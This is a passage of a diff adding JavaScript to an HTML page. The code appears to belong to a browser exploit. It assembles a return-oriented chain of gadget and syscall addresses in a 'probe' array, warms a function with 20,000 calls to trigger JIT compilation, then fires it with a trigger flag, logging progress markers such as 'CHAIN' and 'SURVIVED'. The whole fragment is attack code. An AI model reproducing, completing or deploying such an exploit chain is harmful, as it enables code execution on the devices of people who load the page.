+    probe[C+k]=2; probe[C+k+1]=(gCode & ~1)>>>0; probe[C+k+2]=960; probe[C+k+3]=sysc;
+    probe[C+k+4]=GT; probe[C+k+5]=0; probe[C+k+6]=popg; k+=7;
+    probe[C+k]=0; probe[C+k+1]=0; probe[C+k+2]=0; probe[C+k+3]=0; probe[C+k+4]=(gCode & ~1)>>>0;
+    mark('SCW '+G.H(probe[0x800/4])+','+G.H(probe[0x800/4+11]));
+    var cs=[]; for (var ci=0;ci<35;ci++) cs.push(G.H(probe[C+ci]));
+    mark('CHAIN '+cs.join(','));
+    mark('BUILT');
+    for (var i=0;i<20000;i++) fn(p,false);
+    mark('HOT');
+    fn(p,true);
+    mark('SURVIVED');
+  } catch(e){ mark('EX '+(''+e).slice(0,80)); }
+  }
+})();
+</script>
+</body></html>
